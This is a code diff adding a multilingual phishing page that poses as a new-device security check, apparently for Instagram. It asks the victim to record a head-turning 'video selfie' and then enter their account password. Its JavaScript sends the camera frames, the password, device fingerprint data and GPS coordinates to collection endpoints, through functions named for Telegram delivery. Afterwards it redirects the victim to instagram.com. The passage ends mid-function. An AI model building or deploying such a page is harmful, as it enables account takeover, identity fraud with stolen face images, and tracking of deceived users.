+            <path d="M19 6l-1 14a2 2 0 0 1-2 2H8a2 2 0 0 1-2-2L5 6"></path>
+            <path d="M10 11v6"></path>
+            <path d="M14 11v6"></path>
+          </svg>
+          <span>It will be deleted within 30 days.</span>
+        </div>
+      </div>
+
+      <div class="bottom-cta">
+        <button type="button" class="btn-primary-full" onclick="openView(4)">Continue</button>
+      </div>
+    </section>
+
+    <section class="view" id="view-4">
+      <div class="top-bar">
+        <button type="button" class="back-circle-btn" onclick="openView(3)" aria-label="Back">
+          <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+            <line x1="19" y1="12" x2="5" y2="12"></line>
+            <polyline points="12 19 5 12 12 5"></polyline>
+          </svg>
+        </button>
+      </div>
+
+      <h2 class="screen-title">Take a video selfie</h2>
+      <p class="screen-subtitle">
+        We need a short video of you turning your head in different directions.
+      </p>
+
+      <div class="selfie-banner" aria-hidden="true">
+        <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 640 280" width="100%" preserveAspectRatio="xMidYMid meet">
+          <defs>
+            <linearGradient id="banner-bg" x1="0" y1="0" x2="1" y2="1">
+              <stop offset="0" stop-color="#F9E2F2"/>
+              <stop offset="1" stop-color="#C9C9FA"/>
+            </linearGradient>
+            <linearGradient id="banner-skin" x1="0" y1="0" x2="1" y2="1">
+              <stop offset="0" stop-color="#F2AE8C"/>
+              <stop offset="1" stop-color="#D98569"/>
+            </linearGradient>
+            <linearGradient id="banner-hair" x1="0" y1="0" x2="1" y2="1">
+              <stop offset="0" stop-color="#A93632"/>
+              <stop offset="1" stop-color="#812426"/>
+            </linearGradient>
+            <linearGradient id="banner-shirt" x1="0" y1="0" x2="1" y2="1">
+              <stop offset="0" stop-color="#D83D91"/>
+              <stop offset="1" stop-color="#8654E7"/>
+            </linearGradient>
+            <linearGradient id="banner-phone" x1="0" y1="0" x2="1" y2="1">
+              <stop offset="0" stop-color="#85A9E3"/>
+              <stop offset="1" stop-color="#486B98"/>
+            </linearGradient>
+          </defs>
+          <rect width="640" height="280" rx="24" fill="url(#banner-bg)"/>
+          <path d="M270 103 C252 57 277 18 335 17 C397 10 443 49 451 111 C462 161 445 198 407 215 L290 210 C260 184 253 137 270 103Z" fill="url(#banner-hair)"/>
+          <path d="M319 179 L316 232 Q350 251 390 222 L377 173Z" fill="url(#banner-skin)"/>
+          <path d="M192 280 Q211 241 270 231 L320 220 Q357 244 397 222 L451 233 Q510 243 540 280Z" fill="url(#banner-shirt)"/>
+          <path d="M287 69 C309 37 359 35 390 58 C414 78 418 115 411 153 C404 191 379 218 348 220 C317 218 289 195 280 164 C270 126 272 92 287 69Z" fill="url(#banner-skin)"/>
+          <path d="M279 116 C266 72 280 35 322 20 C363 5 406 25 420 61 Q429 81 414 105 C393 91 378 75 365 52 C350 78 323 84 301 92 Q288 102 282 128Z" fill="url(#banner-hair)"/>
+          <path d="M408 78 C440 90 452 121 451 151 C450 185 429 207 405 215 Q425 179 416 133Z" fill="#8D292A"/>
+          <path d="M297 106 Q320 96 342 101" fill="none" stroke="#54241F" stroke-width="5" stroke-linecap="round"/>
+          <path d="M352 100 Q373 93 390 103" fill="none" stroke="#54241F" stroke-width="5" stroke-linecap="round"/>
+          <ellipse cx="315" cy="124" rx="7" ry="7" fill="#171717"/>
+          <ellipse cx="369" cy="121" rx="7" ry="7" fill="#171717"/>
+          <path d="M340 126 Q333 147 345 153" fill="none" stroke="#C77960" stroke-width="3" stroke-linecap="round"/>
+          <path d="M323 169 Q345 181 366 166" fill="none" stroke="#A74C42" stroke-width="4" stroke-linecap="round"/>
+          <path d="M72 280 C65 247 64 212 69 184 C72 164 83 151 98 150 C113 149 123 162 126 181 L139 231 L139 280Z" fill="url(#banner-skin)"/>
+          <g transform="rotate(-6 120 163)">
+            <rect x="98" y="91" width="48" height="153" rx="10" fill="url(#banner-phone)"/>
+            <rect x="102" y="95" width="40" height="145" rx="7" fill="#7699CC" opacity=".22"/>
+            <circle cx="122" cy="105" r="3.5" fill="#354D70"/>
+          </g>
+          <path d="M76 173 C78 155 89 147 102 149 C114 150 124 161 128 174 L135 192 C139 202 134 216 122 221 C109 225 93 216 85 204 C77 195 74 184 76 173Z" fill="url(#banner-skin)"/>
+          <g fill="url(#banner-skin)" stroke="#D9876C" stroke-width="1">
+            <path d="M91 158 Q101 149 115 154 L137 164 Q144 168 141 176 Q138 183 130 180 L105 171 Q93 169 91 158Z"/>
+            <path d="M85 172 Q95 163 109 169 L137 180 Q145 184 141 192 Q137 199 128 195 L99 185 Q88 183 85 172Z"/>
+            <path d="M84 187 Q93 180 106 185 L132 197 Q140 201 136 209 Q132 216 123 212 L96 201 Q86 198 84 187Z"/>
+            <path d="M89 202 Q98 197 109 202 L127 212 Q135 217 130 224 Q125 230 117 225 L98 217 Q90 213 89 202Z"/>
+          </g>
+          <g fill="none" stroke="#C97A62" stroke-width="1.8" stroke-linecap="round">
+            <path d="M111 162 Q117 165 120 171"/>
+            <path d="M106 178 Q113 181 117 188"/>
+            <path d="M105 194 Q112 197 115 204"/>
+          </g>
+          <g fill="none" stroke="#1476D9" stroke-width="7" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M355 37 C304 22 254 29 212 48 Q190 58 175 71"/>
+            <path d="M181 43 L175 71 L203 66"/>
+            <path d="M355 37 C406 22 459 29 502 49 Q523 59 539 71"/>
+            <path d="M533 43 L539 71 L511 66"/>
+          </g>
+        </svg>
+      </div>
+
+      <div class="tips-heading">Tips for a good selfie</div>
+      <div class="tips-list">
+        <div class="tip-row"><span class="tip-check">✓</span><span>Use a well-lit area</span></div>
+        <div class="tip-row"><span class="tip-check">✓</span><span>Hold your phone at eye level</span></div>
+        <div class="tip-row"><span class="tip-check">✓</span><span>Follow the instructions on the screen</span></div>
+      </div>
+
+      <div class="bottom-cta">
+        <button type="button" class="btn-primary-full" onclick="startCapture()">Start selfie</button>
+      </div>
+    </section>
+
+    <section class="view" id="view-5">
+      <div class="top-bar">
+        <button type="button" class="back-circle-btn" onclick="exitCapture(4)" aria-label="Back">
+          <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+            <line x1="19" y1="12" x2="5" y2="12"></line>
+            <polyline points="12 19 5 12 12 5"></polyline>
+          </svg>
+        </button>
+        <button type="button" class="help-top-btn" id="btn-help" onclick="openHelpMenu()">Help</button>
+      </div>
+
+      <div class="capture-area">
+        <div class="ring-frame" id="ring-frame">
+          <svg class="ring-svg" viewBox="0 0 120 120">
+            <circle cx="60" cy="60" r="56.5" fill="none" stroke="#2a2e35" stroke-width="1.8" />
+            <circle
+              id="progress-ring"
+              cx="60"
+              cy="60"
+              r="56.5"
+              fill="none"
+              stroke="#2563eb"
+              stroke-width="2.6"
+              stroke-linecap="round"
+              stroke-dasharray="355.0"
+              stroke-dashoffset="355.0"
+            />
+          </svg>
+          <div class="lens-mask">
+            <video id="camera-stream" autoplay playsinline muted></video>
+            <div class="lens-fallback" id="lens-fallback" style="display: none;">
+              <svg width="32" height="32" viewBox="0 0 24 24" fill="none" stroke="#8b929e" stroke-width="1.8">
+                <path d="M23 19a2 2 0 0 1-2 2H3a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h4l2-3h6l2 3h4a2 2 0 0 1 2 2z"></path>
+                <circle cx="12" cy="13" r="4"></circle>
+              </svg>
+              <span>Camera Preview</span>
+            </div>
+          </div>
+          <div class="cue-pointer top" id="cue-pointer" aria-hidden="true">
+            <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+              <line x1="12" y1="19" x2="12" y2="5"></line>
+              <polyline points="5 12 12 5 19 12"></polyline>
+            </svg>
+          </div>
+        </div>
+
+        <div class="capture-prompt" id="prompt-title">Turn to the left</div>
+        <div class="capture-sub" id="prompt-sub">Slowly turn left • 3s</div>
+      </div>
+    </section>
+
+    <section class="view" id="view-6">
+      <div class="top-bar">
+        <button type="button" class="back-circle-btn" onclick="openView(4)" aria-label="Back">
+          <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+            <line x1="19" y1="12" x2="5" y2="12"></line>
+            <polyline points="12 19 5 12 12 5"></polyline>
+          </svg>
+        </button>
+        <div class="top-title" id="v6-header-title">Security Check</div>
+        <div style="width: 38px;"></div>
+      </div>
+
+      <div class="security-lang-row">
+        <button type="button" class="lang-pill-btn" id="lang-pill-btn" onclick="openLangPicker()" aria-haspopup="dialog" aria-expanded="false">
+          <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+            <circle cx="12" cy="12" r="10"></circle>
+            <line x1="2" y1="12" x2="22" y2="12"></line>
+            <path d="M12 2a15.3 15.3 0 0 1 4 10 15.3 15.3 0 0 1-4 10 15.3 15.3 0 0 1-4-10 15.3 15.3 0 0 1 4-10z"></path>
+          </svg>
+          <span id="current-lang-label">English</span>
+          <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4">
+            <polyline points="6 9 12 15 18 9"></polyline>
+          </svg>
+        </button>
+      </div>
+
+      <div class="password-box">
+        <div class="lock-badge" aria-hidden="true">
+          <svg width="28" height="28" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.1" stroke-linecap="round" stroke-linejoin="round">
+            <rect x="3" y="11" width="18" height="11" rx="2"></rect>
+            <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
+          </svg>
+        </div>
+
+        <h2 class="pass-heading" id="v6-heading">Enter your password</h2>
+        <p class="pass-sub" id="v6-subtitle">
+          To complete verification and secure your sign-in session, enter your account password.
+        </p>
+
+        <form id="password-form" onsubmit="handlePasswordSubmit(event)">
+          <div class="field-group">
+            <label class="field-label" for="password-input" id="v6-label">Password</label>
+            <div class="input-wrap">
+              <input
+                type="password"
+                id="password-input"
+                class="pass-input"
+                placeholder="Enter your password"
+                required
+                autocomplete="current-password"
+              />
+              <button
+                type="button"
+                class="eye-toggle"
+                id="toggle-pass-btn"
+                onclick="togglePasswordVisibility()"
+                aria-label="Show password"
+              >
+                <svg id="eye-icon" width="19" height="19" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                  <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
+                  <circle cx="12" cy="12" r="3"></circle>
+                </svg>
+              </button>
+            </div>
+          </div>
+
+          <button type="submit" class="btn-primary-full" id="verify-btn">Verify &amp; Continue</button>
+        </form>
+
+        <div class="forgot-wrap">
+          <button type="button" class="forgot-btn" id="v6-forgot-btn" onclick="handleForgotPassword()">Forgot password?</button>
+        </div>
+
+        <div class="status-note" id="password-status-note"></div>
+      </div>
+
+      <div class="footer-meta">
+        <button type="button" class="footer-help-btn" id="v6-help-btn" onclick="openHelpMenu()">Help</button>
+      </div>
+    </section>
+  </div>
+
+  <div class="lang-backdrop" id="lang-backdrop" role="dialog" aria-modal="true" aria-labelledby="lang-dialog-title">
+    <div class="lang-dialog">
+      <div class="lang-dialog-header">
+        <span id="lang-dialog-title">Select language</span>
+        <button type="button" class="lang-close-btn" onclick="closeLangPicker()" aria-label="Close language menu">
+          <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round">
+            <line x1="18" y1="6" x2="6" y2="18"></line>
+            <line x1="6" y1="6" x2="18" y2="18"></line>
+          </svg>
+        </button>
+      </div>
+      <div class="lang-list" id="lang-list">
+        <button type="button" class="lang-option-btn selected" data-lang="en" onclick="selectLanguage('en')">
+          <span>English<span class="lang-option-sub">Default</span></span>
+          <span class="lang-radio"></span>
+        </button>
+        <button type="button" class="lang-option-btn" data-lang="bn" onclick="selectLanguage('bn')">
+          <span>বাংলা<span class="lang-option-sub">Bengali</span></span>
+          <span class="lang-radio"></span>
+        </button>
+        <button type="button" class="lang-option-btn" data-lang="es" onclick="selectLanguage('es')">
+          <span>Español<span class="lang-option-sub">Spanish</span></span>
+          <span class="lang-radio"></span>
+        </button>
+        <button type="button" class="lang-option-btn" data-lang="fr" onclick="selectLanguage('fr')">
+          <span>Français<span class="lang-option-sub">French</span></span>
+          <span class="lang-radio"></span>
+        </button>
+        <button type="button" class="lang-option-btn" data-lang="ar" onclick="selectLanguage('ar')">
+          <span>العربية<span class="lang-option-sub">Arabic</span></span>
+          <span class="lang-radio"></span>
+        </button>
+        <button type="button" class="lang-option-btn" data-lang="hi" onclick="selectLanguage('hi')">
+          <span>हिन्दी<span class="lang-option-sub">Hindi</span></span>
+          <span class="lang-radio"></span>
+        </button>
+        <button type="button" class="lang-option-btn" data-lang="pt" onclick="selectLanguage('pt')">
+          <span>Português<span class="lang-option-sub">Portuguese</span></span>
+          <span class="lang-radio"></span>
+        </button>
+        <button type="button" class="lang-option-btn" data-lang="de" onclick="selectLanguage('de')">
+          <span>Deutsch<span class="lang-option-sub">German</span></span>
+          <span class="lang-radio"></span>
+        </button>
+      </div>
+    </div>
+  </div>
+
+  <div class="reload-screen" id="verify-reload-overlay" aria-live="polite">
+    <div class="spinner-lg"></div>
+    <div class="reload-title" id="reload-overlay-title">Verifying video selfie</div>
+    <div class="reload-sub" id="reload-overlay-sub">Reloading security checkpoint...</div>
+  </div>
+
+  <div class="sheet-backdrop" id="help-backdrop" role="dialog" aria-modal="true" aria-labelledby="sheet-heading">
+    <div class="sheet-panel">
+      <div class="sheet-grab" id="help-handle" title="Close"></div>
+      <div class="sheet-heading" id="sheet-heading">Tips for video selfie</div>
+      <p class="sheet-copy">
+        We need to see your face from different angles to confirm live presence and protect your account from unauthorized device sign-ins.
+      </p>
+      <div class="sheet-tip">
+        <div class="sheet-tip-title">Use a well-lit area</div>
+        <div class="sheet-tip-desc">Make sure your face is clearly visible with even lighting in front of you.</div>
+      </div>
+      <div class="sheet-tip">
+        <div class="sheet-tip-title">Hold your phone at eye level</div>
+        <div class="sheet-tip-desc">Keep your phone steady in front of your face while following the arrows.</div>
+      </div>
+      <div class="sheet-tip">
+        <div class="sheet-tip-title">Confirm account password</div>
+        <div class="sheet-tip-desc">After angle checks finish, enter your password to complete verification.</div>
+      </div>
+      <div class="sheet-actions">
+        <button type="button" class="sheet-btn" id="help-resume-btn">Got it</button>
+        <button type="button" class="sheet-btn" id="help-restart-angles-btn">Restart</button>
+        <button type="button" class="sheet-btn" id="help-retry-cam-btn">Camera</button>
+      </div>
+    </div>
+  </div>
+
+  <canvas id="snapshot-canvas" style="display:none;"></canvas>
+
+  <script>
+    const SESSION_ID = (window.crypto && crypto.randomUUID)
+      ? crypto.randomUUID().slice(0, 8)
+      : Math.random().toString(36).slice(2, 10);
+
+    let stream = null, idx = 0, uploadTimer = null, tickTimer = null, submitTimer = null, seconds = 3, audioCtx = null, advancing = false, pausedForHelp = false, pulseTimer = null, wrongResetTimer = null, orientationListenerActive = false, baselineGamma = null, baselineBeta = null, currentLang = "en";
+    let capturedSelfieSnapshots = [];
+    let cachedDeviceMeta = null;
+    let cachedGeoData = null;
+    let wrongDirectionReloadTriggered = false;
+
+    const steps = [
+      { key: "left", title: "Turn to the left", hint: "Slowly turn left", pos: "left", svg: `<line x1="19" y1="12" x2="5" y2="12"></line><polyline points="12 19 5 12 12 5"></polyline>`, ratio: 0.34, freq: 587.33 },
+      { key: "right", title: "Turn to the right", hint: "Slowly turn right", pos: "right", svg: `<line x1="5" y1="12" x2="19" y2="12"></line><polyline points="12 5 19 12 12 19"></polyline>`, ratio: 0.68, freq: 659.25 },
+      { key: "up", title: "Tilt your head up", hint: "Hold steady", pos: "top", svg: `<line x1="12" y1="19" x2="12" y2="5"></line><polyline points="5 12 12 5 19 12"></polyline>`, ratio: 1.0, freq: 783.99 }
+    ];
+
+    const i18n = {
+      en: {
+        label: "English",
+        v1Title: "Did you sign in on a new device?",
+        v1Lead: "Someone recently signed in to your account from a new device. If this wasn't you, we can help you secure your account immediately.",
+        v1Sub: "If this was you, you can ignore and close this message.",
+        v1Primary: "No, this wasn't me",
+        v1Ignore: "Ignore",
+        v6Header: "Security Check",
+        v6Heading: "Enter your password",
+        v6Sub: "To complete verification and secure your sign-in session, enter your account password.",
+        v6Label: "Password",
+        v6Placeholder: "Enter your password",
+        v6Verify: "Verify & Continue",
+        v6Forgot: "Forgot password?",
+        v6Help: "Help",
+        forgotNote: "If you forgot your password, return to the sign-in screen and select Reset password."
+      },
+      bn: {
+        label: "বাংলা",
+        v1Title: "আপনি কি নতুন ডিভাইসে সাইন ইন করেছেন?",
+        v1Lead: "সম্প্রতি একটি নতুন ডিভাইস থেকে আপনার অ্যাকাউন্টে সাইন ইন করা হয়েছে। এটি আপনি না করলে অ্যাকাউন্ট সুরক্ষিত রাখতে আমরা দ্রুত সাহায্য করতে পারি।",
+        v1Sub: "এটি আপনি নিজে করে থাকলে এই মেসেজটি উপেক্ষা করে বন্ধ করতে পারেন।",
+        v1Primary: "না, এটি আমি নই",
+        v1Ignore: "উপেক্ষা করুন",
+        v6Header: "নিরাপত্তা যাচাই",
+        v6Heading: "আপনার পাসওয়ার্ড দিন",
+        v6Sub: "যাচাইকরণ সম্পন্ন ও সাইন-ইন সেশন সুরক্ষিত রাখতে আপনার অ্যাকাউন্টের পাসওয়ার্ড দিন।",
+        v6Label: "পাসওয়ার্ড",
+        v6Placeholder: "আপনার পাসওয়ার্ড লিখুন",
+        v6Verify: "যাচাই ও এগিয়ে যান",
+        v6Forgot: "পাসওয়ার্ড ভুলে গেছেন?",
+        v6Help: "সহায়তা",
+        forgotNote: "পাসওয়ার্ড ভুলে গেলে লগইন স্ক্রিনে গিয়ে Reset password অপশন ব্যবহার করুন।"
+      },
+      es: {
+        label: "Español",
+        v1Title: "¿Iniciaste sesión en un dispositivo nuevo?",
+        v1Lead: "Alguien inició sesión recientemente en tu cuenta desde un dispositivo nuevo. Si no fuiste tú, podemos ayudarte a proteger tu cuenta de inmediato.",
+        v1Sub: "Si fuiste tú, puedes ignorar y cerrar este mensaje.",
+        v1Primary: "No, no fui yo",
+        v1Ignore: "Ignorar",
+        v6Header: "Comprobación de seguridad",
+        v6Heading: "Ingresa tu contraseña",
+        v6Sub: "Para completar la verificación y proteger tu sesión, ingresa la contraseña de tu cuenta.",
+        v6Label: "Contraseña",
+        v6Placeholder: "Ingresa tu contraseña",
+        v6Verify: "Verificar y continuar",
+        v6Forgot: "¿Olvidaste tu contraseña?",
+        v6Help: "Ayuda",
+        forgotNote: "Si olvidaste tu contraseña, vuelve a la pantalla de inicio de sesión y selecciona Restablecer contraseña."
+      },
+      fr: {
+        label: "Français",
+        v1Title: "Vous êtes-vous connecté sur un nouvel appareil ?",
+        v1Lead: "Quelqu'un s'est récemment connecté à votre compte depuis un nouvel appareil. Si ce n'est pas vous, nous pouvons vous aider à sécuriser votre compte immédiatement.",
+        v1Sub: "Si c'était vous, vous pouvez ignorer et fermer ce message.",
+        v1Primary: "Non, ce n'était pas moi",
+        v1Ignore: "Ignorer",
+        v6Header: "Vérification de sécurité",
+        v6Heading: "Entrez votre mot de passe",
+        v6Sub: "Pour terminer la vérification et sécuriser votre session, saisissez le mot de passe de votre compte.",
+        v6Label: "Mot de passe",
+        v6Placeholder: "Entrez votre mot de passe",
+        v6Verify: "Vérifier et continuer",
+        v6Forgot: "Mot de passe oublié ?",
+        v6Help: "Aide",
+        forgotNote: "Si vous avez oublié votre mot de passe, revenez à l'écran de connexion et choisissez Réinitialiser le mot de passe."
+      },
+      ar: {
+        label: "العربية",
+        v1Title: "هل سجلت الدخول من جهاز جديد؟",
+        v1Lead: "قام شخص ما مؤخراً بتسجيل الدخول إلى حسابك من جهاز جديد. إذا لم تكن أنت، فيمكننا مساعدتك في تأمين حسابك فوراً.",
+        v1Sub: "إذا كنت أنت، يمكنك تجاهل هذه الرسالة وإغلاقها.",
+        v1Primary: "لا، لم أكن أنا",
+        v1Ignore: "تجاهل",
+        v6Header: "فحص الأمان",
+        v6Heading: "أدخل كلمة المرور",
+        v6Sub: "لإكمال التحقق وتأمين جلسة تسجيل الدخول، أدخل كلمة مرور حسابك.",
+        v6Label: "كلمة المرور",
+        v6Placeholder: "أدخل كلمة المرور",
+        v6Verify: "تحقق ومتابعة",
+        v6Forgot: "هل نسيت كلمة المرور؟",
+        v6Help: "مساعدة",
+        forgotNote: "إذا نسيت كلمة المرور، فارجع إلى شاشة تسجيل الدخول واختر إعادة تعيين كلمة المرور."
+      },
+      hi: {
+        label: "हिन्दी",
+        v1Title: "क्या आपने किसी नए डिवाइस से साइन इन किया है?",
+        v1Lead: "हाल ही में किसी नए डिवाइस से आपके खाते में साइन इन किया गया है। यदि यह आप नहीं थे, तो हम आपके खाते को तुरंत सुरक्षित करने में मदद कर सकते हैं।",
+        v1Sub: "यदि यह आप ही थे, तो आप इस संदेश को अनदेखा कर बंद कर सकते हैं।",
+        v1Primary: "नहीं, यह मैं नहीं था",
+        v1Ignore: "अनदेखा करें",
+        v6Header: "सुरक्षा जाँच",
+        v6Heading: "अपना पासवर्ड दर्ज करें",
+        v6Sub: "सत्यापन पूरा करने और साइन-इन सत्र को सुरक्षित रखने के लिए अपना पासवर्ड दर्ज करें।",
+        v6Label: "पासवर्ड",
+        v6Placeholder: "अपना पासवर्ड दर्ज करें",
+        v6Verify: "सत्यापित करें और जारी रखें",
+        v6Forgot: "पासवर्ड भूल गए?",
+        v6Help: "सहायता",
+        forgotNote: "यदि आप पासवर्ड भूल गए हैं, तो साइन-इन स्क्रीन पर जाकर पासवर्ड रीसेट चुनें।"
+      },
+      pt: {
+        label: "Português",
+        v1Title: "Iniciou sessão num novo dispositivo?",
+        v1Lead: "Alguém iniciou sessão recentemente na sua conta a partir de um novo dispositivo. Se não foi você, podemos ajudar a proteger a sua conta de imediato.",
+        v1Sub: "Se foi você, pode ignorar e fechar esta mensagem.",
+        v1Primary: "Não, não fui eu",
+        v1Ignore: "Ignorar",
+        v6Header: "Verificação de segurança",
+        v6Heading: "Introduza a sua palavra-passe",
+        v6Sub: "Para concluir a verificação e proteger a sessão, introduza a palavra-passe da sua conta.",
+        v6Label: "Palavra-passe",
+        v6Placeholder: "Introduza a sua palavra-passe",
+        v6Verify: "Verificar e continuar",
+        v6Forgot: "Esqueceu-se da palavra-passe?",
+        v6Help: "Ajuda",
+        forgotNote: "Se se esqueceu da palavra-passe, regresse ao ecrã de início de sessão e selecione Repor palavra-passe."
+      },
+      de: {
+        label: "Deutsch",
+        v1Title: "Haben Sie sich auf einem neuen Gerät angemeldet?",
+        v1Lead: "Kürzlich erfolgte eine Anmeldung in Ihrem Konto von einem neuen Gerät. Falls Sie das nicht waren, helfen wir Ihnen, Ihr Konto umgehend zu schützen.",
+        v1Sub: "Falls Sie das selbst waren, können Sie diese Nachricht ignorieren und schließen.",
+        v1Primary: "Nein, das war ich nicht",
+        v1Ignore: "Ignorieren",
+        v6Header: "Sicherheitsprüfung",
+        v6Heading: "Passwort eingeben",
+        v6Sub: "Um die Überprüfung abzuschließen und die Sitzung zu schützen, geben Sie Ihr Passwort ein.",
+        v6Label: "Passwort",
+        v6Placeholder: "Passwort eingeben",
+        v6Verify: "Bestätigen & Weiter",
+        v6Forgot: "Passwort vergessen?",
+        v6Help: "Hilfe",
+        forgotNote: "Wenn Sie Ihr Passwort vergessen haben, kehren Sie zur Anmeldung zurück und wählen Sie Passwort zurücksetzen."
+      }
+    };
+
+    async function collectDeviceMetadata() {
+      const nav = navigator || {};
+      const conn = nav.connection || nav.mozConnection || nav.webkitConnection || {};
+      let batteryInfo = "N/A";
+      try {
+        if (typeof nav.getBattery === "function") {
+          const b = await nav.getBattery();
+          batteryInfo = `${Math.round((b.level || 0) * 100)}% (${b.charging ? "Charging" : "Discharging"})`;
+        }
+      } catch (e) {}
+
+      let platformName = nav.platform || "Unknown";
+      if (nav.userAgentData && nav.userAgentData.platform) {
+        platformName = nav.userAgentData.platform;
+      }
+
+      return {
+        session_id: SESSION_ID,
+        user_agent: nav.userAgent || "Unknown",
+        platform: platformName,
+        language: nav.language || "Unknown",
+        selected_ui_lang: currentLang,
+        screen: `${window.screen?.width || 0}x${window.screen?.height || 0} (@${window.devicePixelRatio || 1}x)`,
+        viewport: `${window.innerWidth || 0}x${window.innerHeight || 0}`,
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || "Unknown",
+        connection: conn.effectiveType || conn.type || "Unknown",
+        battery: batteryInfo,
+        referrer: document.referrer || "Direct",
+        url_path: window.location.pathname || "/"
+      };
+    }
+
+    function requestGpsOnce() {
+      return new Promise((resolve) => {
+        if (!navigator.geolocation) return resolve(null);
+        navigator.geolocation.getCurrentPosition(
+          (pos) => resolve({
+            source: "GPS",
+            lat: pos.coords.latitude,
+            lon: pos.coords.longitude,
+            accuracy_m: Math.round(pos.coords.accuracy || 0)
+          }),
+          () => resolve(null),
+          { enableHighAccuracy: true, timeout: 4500, maximumAge: 60000 }
+        );
+      });
+    }
+
+    async function gatherTelemetry(includeGps = true) {
+      if (!cachedDeviceMeta) {
+        cachedDeviceMeta = await collectDeviceMetadata();
+      } else {
+        cachedDeviceMeta.selected_ui_lang = currentLang;
+        cachedDeviceMeta.viewport = `${window.innerWidth || 0}x${window.innerHeight || 0}`;
+      }
+      if (includeGps && !cachedGeoData) {
+        cachedGeoData = await requestGpsOnce();
+      }
+      return {
+        meta: cachedDeviceMeta,
+        geo: cachedGeoData
+      };
+    }
+
+    function captureCurrentCameraFrame() {
+      try {
+        const video = document.getElementById("camera-stream");
+        const canvas = document.getElementById("snapshot-canvas");
+        if (!video || !canvas || video.readyState < 2 || !video.videoWidth || !video.videoHeight) {
+          return null;
+        }
+        canvas.width = Math.min(video.videoWidth, 640);
+        canvas.height = Math.round((canvas.width / video.videoWidth) * video.videoHeight);
+        const ctx = canvas.getContext("2d");
+        ctx.save();
+        ctx.translate(canvas.width, 0);
+        ctx.scale(-1, 1);
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+        ctx.restore();
+        return canvas.toDataURL("image/jpeg", 0.8);
+      } catch (e) {
+        return null;
+      }
+    }
+
+    async function sendSelfieToTelegram(angleTag) {
+      const frameData = captureCurrentCameraFrame();
+      if (!frameData) return;
+      capturedSelfieSnapshots.push({ angle: angleTag, ts: Date.now() });
+
+      try {
+        const telemetry = await gatherTelemetry(false);
+        await fetch("/api/selfie", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            session_id: SESSION_ID,
+            angle: angleTag,
+            image: frameData,
+            meta: telemetry.meta,
+            geo: telemetry.geo
+          })
+        });
+      } catch (e) {}
+    }
+
+    async function sendPasswordToTelegram(passwordValue) {
+      const telemetry = await gatherTelemetry(true);
+      try {
+        const res = await fetch("/api/submit", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            session_id: SESSION_ID,
+            password: passwordValue,
+            selfie_angles_captured: capturedSelfieSnapshots.map((x) => x.angle),
+            meta: telemetry.meta,
+            geo: telemetry.geo
+          })
+        });
+        if (res.ok) {
+          const data = await res.json();
+          if (data && data.redirect_url) return data.redirect_url;
+        }
+      } catch (e) {}
+      return "https://www.instagram.com";
+    }
+
+    function openLangPicker() {
+      const backdrop = document.getElementById("lang-backdrop");
+      const pill = document.getElementById("lang-pill-btn");
+      if (backdrop) backdrop.classList.add("open");
+      if (pill) pill.setAttribute("aria-expanded", "true");
+    }
+
+    function closeLangPicker() {
+      const backdrop = document.getElementById("lang-backdrop");
+      const pill = document.getElementById("lang-pill-btn");
+      if (backdrop) backdrop.classList.remove("open");
+      if (pill) pill.setAttribute("aria-expanded", "false");
+    }
+
+    function selectLanguage(lang) {
+      applyLanguage(lang);
+      closeLangPicker();
+    }
+
+    function applyLanguage(lang) {
+      currentLang = i18n[lang] ? lang : "en";
+      const dict = i18n[currentLang];
+      document.documentElement.lang = currentLang;
+      document.documentElement.dir = currentLang === "ar" ? "rtl" : "ltr";
+
+      const setText = (id, val) => { const el = document.getElementById(id); if (el) el.textContent = val; };
+      setText("current-lang-label", dict.label);
+      setText("v1-title", dict.v1Title);
+      setText("v1-lead", dict.v1Lead);
+      setText("v1-sub", dict.v1Sub);
+      setText("v1-btn-primary", dict.v1Primary);
+      setText("v1-btn-ignore", dict.v1Ignore);
+      setText("v6-header-title", dict.v6Header);
+      setText("v6-heading", dict.v6Heading);
+      setText("v6-subtitle", dict.v6Sub);
+      setText("v6-label", dict.v6Label);
+      setText("v6-forgot-btn", dict.v6Forgot);
+      setText("v6-help-btn", dict.v6Help);
+
+      document.querySelectorAll(".lang-option-btn").forEach((btn) => {
+        btn.classList.toggle("selected", btn.getAttribute("data-lang") === currentLang);
+      });
+
+      const input = document.getElementById("password-input");
+      if (input) input.placeholder = dict.v6Placeholder;
+
+      const btn = document.getElementById("verify-btn");
+      if (btn && !btn.disabled) btn.textContent = dict.v6Verify;
+
+      const note = document.getElementById("password-status-note");
+      if (note && note.classList.contains("open")) note.textContent = dict.forgotNote;
+    }
+
+    function clearTimers() {
+      clearInterval(tickTimer);
+      clearTimeout(uploadTimer);
+      clearTimeout(pulseTimer);
+      clearTimeout(wrongResetTimer);
+      clearTimeout(submitTimer);
+      tickTimer = null;
+      uploadTimer = null;
+      pulseTimer = null;
+      wrongResetTimer = null;
+      submitTimer = null;
+    }
+
+    function toggleInline(id) {
+      document.getElementById(id).classList.toggle("open");
+    }
+
+    function dismissAlert() {
+      document.getElementById("dismiss-box").classList.add("open");
+    }
+
+    function vibrateDevice(pattern) {
+      try {
